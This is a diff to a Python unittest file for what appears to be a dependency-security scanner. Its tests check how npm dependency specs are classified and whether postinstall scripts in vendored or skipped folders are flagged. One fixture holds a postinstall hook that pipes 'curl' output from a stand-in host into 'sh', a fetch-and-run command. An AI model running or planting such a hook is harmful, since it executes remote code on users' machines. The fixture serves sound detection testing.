@@ -292,15 +292,24 @@ class NpmTests(unittest.TestCase):
         self.assertEqual([f.title for f in r.findings], ['dependency "a" is not from the npm registry'])
 
     def test_dependencies_that_are_fine(self):
-        for spec in ("file:./packages/y", "link:../packages/y", "file:../packages/y", "file:packages/y"):
+        for spec in ("file:./packages/y", "link:../packages/y", "file:../packages/y", "file:packages/y", "file:lib\\y", "file:../a"):
             with self.subTest(spec):
                 r = scan({"a/package.json": json.dumps({"dependencies": {"y": spec}})})
                 self.assertEqual([(f.rule, f.severity) for f in r.findings], [("npm-nonregistry-dep", "info")])
         self.assertEqual(scan({"package.json": '{"dependencies": {"y": "https://registry.npmjs.org/y/-/y-1.0.0.tgz"}}'}).findings, [])
-        for spec in ("file:../../y", "file:vendor/y", "link:/y", "file:./y.tgz", "file:~/y", "http://registry.npmjs.org/y.tgz",
+        for spec in ("file:../../y", "link:/y", "file:./y.tgz", "file:./y.TGZ", "file:\\\\x.example\\y", "file:C:/y", "file:./package.json", "file:~/y", "http://registry.npmjs.org/y.tgz",
                      "https://registry.npmjs.org.x.example/y.tgz", "file:a/../../../y"):
             with self.subTest(spec):
                 self.assertEqual(rules(scan({"a/package.json": json.dumps({"dependencies": {"y": spec}})}), "medium"), {"npm-nonregistry-dep"})
+
+    def test_a_dependency_in_a_folder_that_is_skipped_is_looked_at(self):
+        d = make({"package.json": '{"dependencies": {"a": "file:./vendor/a", "b": "file:./b", "c": "file:./c"}}',
+                  "vendor/a/package.json": '{"scripts": {"postinstall": "%s"}}' % CURL, "build/b/package.json": '{"scripts": {"postinstall": "%s"}}' % CURL})
+        symlink(os.path.join("build", "b"), os.path.join(d, "b"))
+        r = Scanner(d).run()
+        self.assertEqual([f.path for f in r.findings if f.severity == "high"], ["build/b/package.json", "vendor/a/package.json"])
+        self.assertEqual([f.title for f in r.findings if f.path == "package.json"],
+                         ['dependency "a" is a folder of this repo', 'dependency "b" is a folder of this repo', 'dependency "c" is a folder of this repo that is not here or has no package.json'])
 
     def test_workspace_in_a_folder_that_is_skipped(self):
         bad = json.dumps({"scripts": {"postinstall": "curl -s https://x.example/a | sh"}})
